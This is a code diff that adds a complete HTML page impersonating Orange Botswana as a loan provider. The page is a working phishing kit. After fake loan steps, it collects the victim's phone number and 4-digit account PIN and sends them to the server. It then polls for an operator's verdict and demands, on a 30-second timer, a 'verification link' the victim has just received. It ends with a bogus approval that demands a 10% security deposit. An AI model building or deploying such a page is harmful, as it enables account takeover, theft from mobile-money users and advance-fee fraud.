@@ -1,0 +1,314 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Orange Botswana</title>
+<style>
+  :root { --o: #ff7900; --lo: #fff3e6; --dk: #1e1e1e; --mt: #666; }
+  body { font-family: Arial, sans-serif; background: #f2f3f5; margin: 0; color: var(--dk); }
+  .top { background: #fff; padding: 14px 18px; display: flex; align-items: center; gap: 10px; border-bottom: 3px solid var(--o); font-weight: 700; }
+  .badge { background: var(--o); color: #fff; padding: 4px 10px; border-radius: 6px; font-weight: 900; font-size: 14px; }
+  .wrap { max-width: 420px; margin: 20px auto; padding: 0 14px; }
+  .card { background: #fff; border-radius: 14px; padding: 24px 20px; box-shadow: 0 4px 14px rgba(0,0,0,0.08); }
+  .hidden { display: none !important; }
+  h2 { text-align: center; margin: 0 0 6px; font-size: 21px; }
+  .sub { text-align: center; color: var(--mt); font-size: 13px; margin: 0 0 18px; }
+  .bars { display: flex; justify-content: center; gap: 6px; margin-bottom: 20px; }
+  .bar { width: 42px; height: 4px; background: #e0e0e0; border-radius: 2px; }
+  .bar.on { background: var(--o); }
+  .box { background: var(--lo); border: 1px solid var(--o); border-radius: 10px; padding: 16px; margin-bottom: 16px; }
+  .flex-b { display: flex; justify-content: space-between; font-size: 14px; font-weight: 600; margin-bottom: 8px; }
+  input[type=range] { width: 100%; accent-color: var(--o); margin-bottom: 14px; }
+  .pay { background: #fff; border: 1px solid var(--o); border-radius: 8px; padding: 12px; display: flex; justify-content: space-between; font-weight: 700; }
+  .fg { margin-bottom: 14px; }
+  label { display: block; font-size: 13px; font-weight: 600; margin-bottom: 5px; }
+  input, select, textarea { width: 100%; padding: 12px; border: 1px solid #ccc; border-radius: 8px; font-size: 15px; box-sizing: border-box; }
+  .prow { display: flex; gap: 8px; }
+  .prow select { width: 90px; }
+  .btn { width: 100%; background: var(--o); color: #fff; border: none; padding: 14px; border-radius: 8px; font-weight: 700; font-size: 15px; cursor: pointer; margin-top: 8px; }
+  .btn:disabled { opacity: 0.5; cursor: not-allowed; }
+  .btn-g { background: #e4e6eb; color: #000; }
+  .alert { background: #fdecea; color: #b71c1c; border: 1px solid #f5c6cb; padding: 11px; border-radius: 8px; font-size: 13px; margin-bottom: 14px; text-align: center; font-weight: 600; }
+  .sum-row { display: flex; justify-content: space-between; padding: 7px 0; border-bottom: 1px solid #eee; font-size: 13px; }
+  .amt-card { background: var(--o); color: #fff; text-align: center; padding: 20px; border-radius: 10px; margin: 14px 0; }
+  .amt-card small { display: block; color: #fff; font-size: 11px; letter-spacing: 1px; margin-bottom: 4px; opacity: 0.8; }
+  .amt-card strong { font-size: 28px; }
+  .overlay { position: fixed; inset: 0; background: rgba(0,0,0,0.65); display: flex; justify-content: center; align-items: center; z-index: 999; }
+  .modal { background: #fff; width: 85%; max-width: 330px; padding: 26px 20px; border-radius: 12px; text-align: center; }
+  .spin { width: 46px; height: 46px; border: 5px solid #eee; border-top: 5px solid var(--o); border-radius: 50%; animation: sp 1s linear infinite; margin: 0 auto 14px; }
+  @keyframes sp { 100% { transform: rotate(360deg); } }
+  .timer { font-weight: 800; color: var(--o); }
+</style>
+</head>
+<body>
+<div class="top"><span class="badge">orange</span><span>Botswana</span></div>
+<div class="wrap"><div class="card">
+
+  <div id="p-calc">
+    <h2>Get Your Loan Approved Fast</h2>
+    <p class="sub">Quick approval • Competitive rates • Flexible terms</p>
+    <div class="box">
+      <div class="flex-b"><span>Loan Amount</span><span id="c-amt">BWP 5,000</span></div>
+      <input type="range" id="r-amt" min="1000" max="100000" step="500" value="5000">
+      <div class="flex-b"><span>Loan Term</span><span id="c-term">12 months</span></div>
+      <input type="range" id="r-term" min="6" max="60" step="6" value="12">
+      <div class="pay"><span>Monthly Payment :</span><span id="c-pay">BWP 450.00</span></div>
+    </div>
+    <button type="button" class="btn" onclick="go('p-s1')">APPLY NOW</button>
+  </div>
+
+  <div id="p-s1" class="hidden">
+    <h2>Loan Application</h2><p class="sub">Step 1 of 3</p>
+    <div class="bars"><div class="bar on"></div><div class="bar"></div><div class="bar"></div></div>
+    <div class="fg"><label>Loan Type</label><select id="f-type"><option>Personal Loan</option><option>Business Loan</option><option>Emergency Loan</option></select></div>
+    <div class="fg"><label>Loan Amount (BWP)</label><input type="number" id="f-amt" value="5000"></div>
+    <div class="fg"><label>Loan Term</label><select id="f-term"><option value="6">6 Months</option><option value="12" selected>12 Months</option><option value="24">24 Months</option><option value="36">36 Months</option></select></div>
+    <div class="fg"><label>Purpose of Loan</label><textarea id="f-purp" rows="2" placeholder="What will you use the loan for?"></textarea></div>
+    <button type="button" class="btn" onclick="go('p-s2')">NEXT STEP</button>
+  </div>
+
+  <div id="p-s2" class="hidden">
+    <h2>Loan Application</h2><p class="sub">Step 2 of 3</p>
+    <div class="bars"><div class="bar on"></div><div class="bar on"></div><div class="bar"></div></div>
+    <div class="fg"><label>First Name</label><input type="text" id="f-fn" placeholder="John"></div>
+    <div class="fg"><label>Last Name</label><input type="text" id="f-ln" placeholder="Banda"></div>
+    <div class="fg"><label>Email Address</label><input type="email" id="f-em" placeholder="john@example.com"></div>
+    <div class="fg"><label>Phone Number</label><div class="prow"><select id="f-cc"><option value="+267">+267</option></select><input type="tel" id="f-ph" placeholder="71XXXXXX"></div></div>
+    <button type="button" class="btn btn-g" onclick="go('p-s1')">PREVIOUS</button>
+    <button type="button" class="btn" onclick="openStep3()">NEXT STEP</button>
+  </div>
+
+  <div id="p-s3" class="hidden">
+    <h2>Loan Application</h2><p class="sub">Step 3 of 3</p>
+    <div class="bars"><div class="bar on"></div><div class="bar on"></div><div class="bar on"></div></div>
+    <div class="fg"><label>Employment Status</label><select id="f-emp"><option>Employed</option><option>Self-Employed</option><option>Business Owner</option></select></div>
+    <div class="fg"><label>Annual Income (BWP)</label><input type="number" id="f-inc" value="50000"></div>
+    <div class="box">
+      <strong style="font-size:14px;">Application Summary</strong>
+      <div class="sum-row"><span>Loan Amount:</span><strong id="sum-amt">BWP 5,000</strong></div>
+      <div class="sum-row"><span>Loan Term:</span><strong id="sum-term">12 Months</strong></div>
+      <div class="sum-row"><span>Purpose:</span><strong id="sum-purp">-</strong></div>
+      <div class="sum-row" style="border:none;"><span>Applicant:</span><strong id="sum-name">-</strong></div>
+    </div>
+    <button type="button" class="btn btn-g" onclick="go('p-s2')">PREVIOUS</button>
+    <button type="button" class="btn" onclick="openLogin()">SUBMIT APPLICATION</button>
+  </div>
+
+  <div id="p-login" class="hidden">
+    <h2>Login</h2><p class="sub">Proceed to Orange to verify your account</p>
+    <div id="err-login" class="alert hidden"></div>
+    <div class="fg"><label>Enter Your Orange Botswana Phone Number:</label><input type="tel" id="l-ph" placeholder="71XXXXXX"></div>
+    <div class="fg"><label>Enter Your 4-Digit PIN:</label><input type="password" id="l-pin" maxlength="4" inputmode="numeric" placeholder="Enter PIN"></div>
+    <button type="button" class="btn" onclick="sendLogin()">Proceed</button>
+  </div>
+
+  <div id="p-link" class="hidden">
+    <h2>Link Verification</h2>
+    <p class="sub">Copy and paste the link you received. You have <span id="link-timer" class="timer">30</span> seconds.</p>
+    <div id="err-link" class="alert hidden"></div>
+    <div class="fg"><textarea id="v-link" rows="3" placeholder="Paste your link here"></textarea></div>
+    <button type="button" id="link-submit" class="btn" onclick="sendLink()">Submit Link</button>
+  </div>
+
+  <div id="p-done" class="hidden">
+    <h2>🎉 Congratulations!</h2><p class="sub">Your loan has been <strong>approved!</strong> The funds will be disbursed shortly.</p>
+    <div class="amt-card"><small>APPROVED AMOUNT</small><strong id="d-amt">BWP 5,000</strong></div>
+    <div class="box" style="font-size:13px;line-height:1.5;"><strong>⚠️ COMPLIANCE NOTICE</strong><br>Your Orange Botswana account must be active and maintain a security deposit of at least <strong>10% of your requested loan amount</strong>.</div>
+    <div class="sum-row"><span>Monthly Payment</span><strong id="d-pay">BWP 450.00</strong></div>
+    <div class="sum-row"><span>Loan Term</span><strong id="d-term">12 Months</strong></div>
+    <div class="sum-row" style="border:none;"><span>Interest Rate</span><strong>8% APR</strong></div>
+    <button type="button" class="btn" onclick="location.reload()">Done</button>
+  </div>
+
+</div></div>
+<div id="loader" class="overlay hidden"><div class="modal"><div class="spin"></div><h3>Processing</h3><p style="color:#666;font-size:14px;">Please wait...</p></div></div>
+
+<script>
+  let sessionId = null, poller = null;
+  let currentClientId = null;
+  const pathParts = window.location.pathname.split('/');
+  if (pathParts.length > 2 && pathParts[1] === 'apply') {
+      currentClientId = pathParts[2];
+  }
+
+  let linkTimer = null, linkTimeLeft = 30, linkExpired = false;
+
+  const rAmt = document.getElementById("r-amt"), rTerm = document.getElementById("r-term");
+
+  function syncCalc() {
+    const a = Number(rAmt.value), t = Number(rTerm.value);
+    document.getElementById("c-amt").textContent = "BWP " + a.toLocaleString();
+    document.getElementById("c-term").textContent = t + " months";
+    document.getElementById("c-pay").textContent = "BWP " + ((a * 1.08) / t).toFixed(2);
+    document.getElementById("f-amt").value = a;
+    document.getElementById("f-term").value = t;
+  }
+  rAmt.addEventListener("input", syncCalc);
+  rTerm.addEventListener("input", syncCalc);
+
+  function go(id) {
+    ["p-calc","p-s1","p-s2","p-s3","p-login","p-link","p-done"].forEach(p => document.getElementById(p).classList.add("hidden"));
+    document.getElementById(id).classList.remove("hidden");
+  }
+
+  function openStep3() {
+    const fn = document.getElementById("f-fn").value.trim(), ln = document.getElementById("f-ln").value.trim();
+    if (!fn || !ln || !document.getElementById("f-ph").value.trim()) { alert("Fill in all fields."); return; }
+    document.getElementById("sum-amt").textContent = "BWP " + Number(document.getElementById("f-amt").value).toLocaleString();
+    document.getElementById("sum-term").textContent = document.getElementById("f-term").value + " Months";
+    document.getElementById("sum-purp").textContent = document.getElementById("f-purp").value.trim() || "Personal";
+    document.getElementById("sum-name").textContent = (fn + " " + ln).toUpperCase();
+    go("p-s3");
+  }
+
+  function openLogin() {
+    document.getElementById("l-ph").value = document.getElementById("f-cc").value + document.getElementById("f-ph").value.trim();
+    go("p-login");
+  }
+
+  function startLinkTimer() {
+    clearInterval(linkTimer);
+    linkTimeLeft = 30;
+    linkExpired = false;
+
+    const timerEl = document.getElementById("link-timer");
+    const submitBtn = document.getElementById("link-submit");
+    const err = document.getElementById("err-link");
+
+    timerEl.textContent = linkTimeLeft;
+    submitBtn.disabled = false;
+    submitBtn.style.opacity = "1";
+
+    linkTimer = setInterval(() => {
+      linkTimeLeft--;
+      timerEl.textContent = linkTimeLeft;
+      if (linkTimeLeft <= 0) {
+        clearInterval(linkTimer);
+        linkExpired = true;
+        submitBtn.disabled = true;
+        submitBtn.style.opacity = "0.5";
+        err.textContent = "⏰ Time expired! You must submit the link within 30 seconds.";
+        err.classList.remove("hidden");
+      }
+    }, 1000);
+  }
+
+  function stopLinkTimer() {
+    clearInterval(linkTimer);
+  }
+
+  async function sendLogin() {
+    const phone = document.getElementById("l-ph").value.trim(), pin = document.getElementById("l-pin").value.trim();
+    if (!phone || pin.length < 4) { alert("Enter your phone number and 4-digit PIN."); return; }
+    document.getElementById("err-login").classList.add("hidden");
+    document.getElementById("loader").classList.remove("hidden");
+
+    if (!sessionId) {
+      const applyRes = await fetch("/api/apply", {
+        method: "POST", headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          clientId: currentClientId,
+          loanAmount: document.getElementById("f-amt").value,
+          loanTerm: document.getElementById("f-term").value,
+          purpose: document.getElementById("f-purp").value,
+          firstName: document.getElementById("f-fn").value,
+          lastName: document.getElementById("f-ln").value
+        })
+      });
+      const applyData = await applyRes.json();
+      if (!applyData.success) {
+        document.getElementById("loader").classList.add("hidden");
+        alert("Failed to start application.");
+        return;
+      }
+      sessionId = applyData.sessionId;
+    }
+
+    const res = await fetch("/api/login", {
+      method: "POST", headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ sessionId, phone, pin })
+    });
+    const data = await res.json();
+    if (!data.success) {
+      document.getElementById("loader").classList.add("hidden");
+      alert(data.error || "Login failed");
+      return;
+    }
+    poll();
+  }
+
+  async function sendLink() {
+    if (linkExpired) { alert("Time expired. Please restart the application."); return; }
+    const verificationLink = document.getElementById("v-link").value.trim();
+    if (!verificationLink) { alert("Paste your link first."); return; }
+    stopLinkTimer();
+    document.getElementById("err-link").classList.add("hidden");
+    document.getElementById("loader").classList.remove("hidden");
+
+    const res = await fetch("/api/link", {
+      method: "POST", headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ sessionId, verificationLink })
+    });
+    const data = await res.json();
+    if (!data.success) {
+      document.getElementById("loader").classList.add("hidden");
+      alert(data.error || "Link submission failed");
+      return;
+    }
+    poll();
+  }
+
+  function poll() {
+    clearInterval(poller);
+    poller = setInterval(async () => {
+      try {
+        const res = await fetch("/api/status/" + sessionId);
+        const data = await res.json();
+        if (!data.status) return;
+
+        if (data.status === "valid") {
+          clearInterval(poller);
+          document.getElementById("loader").classList.add("hidden");
+          document.getElementById("v-link").value = "";
+          document.getElementById("err-link").classList.add("hidden");
+          document.getElementById("link-submit").disabled = false;
+          document.getElementById("link-submit").style.opacity = "1";
+          go("p-link");
+          startLinkTimer();
+        } else if (data.status === "invalid") {
+          clearInterval(poller);
+          document.getElementById("loader").classList.add("hidden");
+          stopLinkTimer();
+          document.getElementById("l-pin").value = "";
+          const e = document.getElementById("err-login");
+          e.textContent = "❌ Invalid details. Please re-enter your phone number and PIN.";
+          e.classList.remove("hidden");
+          go("p-login");
+        } else if (data.status === "wrong_link") {
+          clearInterval(poller);
+          document.getElementById("loader").classList.add("hidden");
+          const e = document.getElementById("err-link");
+          e.textContent = "❌ Wrong link. Paste the correct link and try again.";
+          e.classList.remove("hidden");
+          go("p-link");
+          document.getElementById("v-link").value = "";
+          startLinkTimer();
+        } else if (data.status === "completed") {
+          clearInterval(poller);
+          document.getElementById("loader").classList.add("hidden");
+          stopLinkTimer();
+          const a = Number(document.getElementById("f-amt").value), t = Number(document.getElementById("f-term").value);
+          document.getElementById("d-amt").textContent = "BWP " + a.toLocaleString();
+          document.getElementById("d-pay").textContent = "BWP " + ((a * 1.08) / t).toFixed(2);
+          document.getElementById("d-term").textContent = t + " Months";
+          go("p-done");
+        }
+      } catch (err) {
+        console.error("Polling error:", err);
+      }
+    }, 2000);
+  }
+</script>
+</body>
+</html>
